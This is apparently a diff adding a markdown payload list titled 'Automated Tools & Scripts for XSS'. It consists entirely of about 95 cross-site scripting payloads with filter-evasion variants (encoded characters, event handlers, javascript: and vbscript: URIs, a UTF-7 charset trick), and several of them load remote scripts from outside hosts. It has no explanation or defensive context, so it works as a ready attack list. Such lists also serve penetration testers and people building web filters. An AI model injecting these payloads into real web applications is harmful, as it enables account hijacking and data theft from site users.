@@ -1,0 +1,95 @@
+# Automated Tools & Scripts for XSS
+
+- "'`><\x00img src=xxx:x onerror=javascript:alert(1)>
+- <--`<img/src=` onerror=confirm``> --!>
+- "`'><script>\x0Bjavascript:alert(535)</script>
+- "`'><script>\x09javascript:alert(1)</script>
+- <script y="><">/*<script* */prompt()</script
+- <IMG SRC="livescript:[code]">
+- "/><img/onerror=\x0Bjavascript:alert(1)\x0Bsrc=xxx:x />
+- <BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert("XSS")>
+- "`'><script>-javascript:alert(518)</script>
+- ";a=prompt,a()//
+- <!'/*"/*/'/*/"/*--></Script><Image SrcSet=K */; OnError=confirm`1` //>
+- <svg onload=write()>
+- <a href=javas&#99;ript:alert(1)>click
+- "`'><script>\x2531javascript:alert(531)</script>
+- <svg/x=">"/onload=confirm()//
+- </TITLE><SCRIPT>alert("XSS");</SCRIPT>
+- "><link rel=import href=data:text/html&comma;&lt;script&gt;alert(1)&lt;&sol;script&gt;
+- "'`>ABC<div style="font-family:'foo'\x3Bx:expression(javascript:alert(1);/*';">DEF
+- "/><img/onerror=\x22javascript:alert(1)\x22src=xxx:x />
+- <A/hREf="j%0aavas%09cript%0a:%09con%0afirm%0d``">z
+- <svg </onload ="1> (_=prompt,_(1)) "">
+- "/><img/onerror=\x60javascript:alert(1)\x60src=xxx:x />
+- "`'><script>\x2Bjavascript:alert(1)</script>
+- "`'><script>\x3Bjavascript:alert(1)</script>
+- <w="/x="y>"/ondblclick=`<`[confir\u006d``]>z
+- "`'><script>\x7Ejavascript:alert(1)</script>
+- "/><img/onerror=\x27javascript:alert(1)\x27src=xxx:x />
+- <x oncut=alert()>x
+- "/><img/onerror=\x20javascript:alert(1)\x20src=xxx:x />
+- "/><img/onerror=\x0Ajavascript:alert(1)\x0Asrc=xxx:x />
+- <BODY BACKGROUND="javascript:alert('XSS')">
+- "><script src=//brutelogic.com.br&sol;1.js&num;
+- <IMG SRC="jav&#x0D;ascript:alert('XSS');">
+- perl -e 'print "<IMG SRC=java\0script:alert(\"XSS\")>";' > out
+- "'`><\x3Cimg src=xxx:x onerror=javascript:alert(1)>
+- "`'><script>\x0Cjavascript:alert(1)</script>
+- <SCRIPT/SRC="http://google.com"></SCRIPT>
+- <INPUT TYPE="IMAGE" SRC="javascript:alert('XSS');">
+- "`'><script>\x2Bjavascript:alert(516)</script>
+- "`'><script>\x00javascript:alert(1)</script>
+- "`'><script>\x0Djavascript:alert(1)</script>
+- <script/"<a"/src=data:=".<a,[8].some(confirm)>
+- "/><img/onerror=\x0Djavascript:alert(1)\x0Dsrc=xxx:x />
+- "`'><script>\x09javascript:alert(507)</script>
+- <iframe/src \/\/onload = prompt(1)
+- "'`>ABC<div style="font-family:'foo'\x7Dx:expression(javascript:alert(1);/*';">DEF
+- "`'><script>\x00javascript:alert(511)</script>
+- <HEAD><META HTTP-EQUIV="CONTENT-TYPE" CONTENT="text/html; charset=UTF-7"> </HEAD>+ADw-SCRIPT+AD4-alert('XSS');+ADw-/SCRIPT+AD4-
+- <OBJECT TYPE="text/x-scriptlet" DATA="http://ha.ckers.org/scriptlet.html"></OBJECT>
+- "`'><script>\x0Bjavascript:alert(1)</script>
+- <script x=">" src=//15.rs></script>
+- \";alert('XSS');//
+- <d3"<"/onclick="1>[confirm``]"<">z
+- "'`><p><svg><script>a='hello\x27;javascript:alert(1)//';</script></p>
+- "/><img/onerror=\x0Cjavascript:alert(1)\x0Csrc=xxx:x />
+- <SCRIPT/XSS SRC="http://google.com"></SCRIPT>
+- "><img src=1 onerror=alert(1)>.gif
+- "`'><script>\x0Cjavascript:alert(515)</script>
+- <IMG SRC="javascript:alert('XSS')"
+- <<SCRIPT>alert("XSS");//<</SCRIPT>
+- <BGSOUND SRC="javascript:alert('XSS');">
+- "`'><script>\x0Ajavascript:alert(519)</script>
+- "><svg onload=alert(1)//
+- <!--><script src=//14.rs>
+- <svg%0Aonload=%09((pro\u006dpt))()//
+- "`'><script>\x20javascript:alert(1)</script>
+- "`'><script>\x7Ejavascript:alert(521)</script>
+- ;1lblah"<iframe/onload=confirm(document.domain);></i>"
+- "`'><script>-javascript:alert(1)</script>
+- "><script src=data:&comma;alert(1)//
+- <SCRIPT SRC=//ha.ckers.org/.j>
+- "-eval("window['pro'%2B'mpt'](8)")-"
+- <d3/onmouseenter=[2].find(confirm)>z
+- "/><img/onerror=\x09javascript:alert(1)\x09src=xxx:x />
+- "`'><script>\x21javascript:alert(1)</script>
+- <embed src=//14.rs>
+- "`'><script>\x20javascript:alert(536)</script>
+- "><img src=x onerror=window.open('https://www.google.com/');>
+- <BODY ONLOAD=alert('XSS')>
+- <details open ontoggle=confirm()>
+- "><iframe%20src="http://google.com"%%203E
+- <a href="javascript%26colon;alert(1)">click
+- "`'><script>\x0Ajavascript:alert(1)</script>
+- <IMG SRC='vbscript:msgbox("XSS")'>
+- <iframe src=http://google.com <
+- <SCRIPT SRC=http://ha.ckers.org/xss.js?< B >
+- "-prompt(8)-"
+- <IMG LOWSRC="javascript:alert('XSS')">
+- <STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
+- "><img src=x onerror=prompt(1);>
+- <sCript x>(((confirm)))``</scRipt x>
+- <IMG DYNSRC="javascript:alert('XSS')">
+- <IMG SRC=" &#14; javascript:alert('XSS');">
